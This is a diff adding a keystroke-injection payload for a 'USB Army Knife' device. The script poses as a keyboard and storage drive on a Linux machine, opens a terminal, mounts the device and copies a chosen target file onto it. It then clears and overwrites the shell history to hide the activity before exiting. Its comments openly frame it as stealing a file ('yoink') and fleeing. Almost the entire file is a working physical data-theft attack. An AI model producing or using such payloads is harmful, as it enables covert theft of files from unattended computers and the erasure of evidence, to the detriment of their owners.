@@ -1,0 +1,51 @@
+REM This script targets a file and yoinks it
+REM Defines variables do you don't have to fill
+REM in a bunch of file paths
+DEFINE #COPY /target/file/path
+DEFINE #DRIVE /drive/file/path
+REM The attackmode lets the USB Army Knife act
+REM as a keyboard and a storage device
+ATTACKMODE HID STORAGE
+REM Changes the LED and displays text.
+REM You'll see a few of these throught 
+REM this script
+LED_OFF
+DISPLAY_CLEAR
+DISPLAY_TEXT 0 0 Arming...
+LED_B
+REM Gives it time to connect
+DELAY 3000
+LED_R
+DISPLAY_CLEAR
+DISPLAY_TEXT 0 0 Armed and ready to yoink
+REM Opens app search
+GUI r
+DELAY 500
+REM Searches for terminal
+STRINGLN xfce4-terminal
+DELAY 3000
+REM This mounts the drive
+STRINGLN udisksctl mount -b /dev/sdb1
+DELAY 6000
+REM This copies a file to the drive
+REM Must change to match the filepath you need
+STRINGLN cp #COPY #DRIVE
+DISPLAY_CLEAR
+DISPLAY_TEXT 0 0 Yoinking in progress...
+REM This pauses to let it finish copying
+DELAY 500
+LED_R
+DISPLAY_CLEAR
+DISPLAY_TEXT 0 0 Ejecting and cleaning up...
+REM This ejects/unmounts the drive
+STRINGLN udisksctl unmount -b /dev/sdb1
+REM The storage drive must be powered off before it can be pulled
+STRINGLN udisksctl power-off -b /dev/sdb
+REM This clears the terminal history
+STRINGLN history -c && history -w
+REM Closes the terminal
+STRINGLN exit
+LED_G
+DISPLAY_CLEAR
+DISPLAY_TEXT 0 0 Once the terminal closes
+DISPLAY_TEXT 0 20 scram!
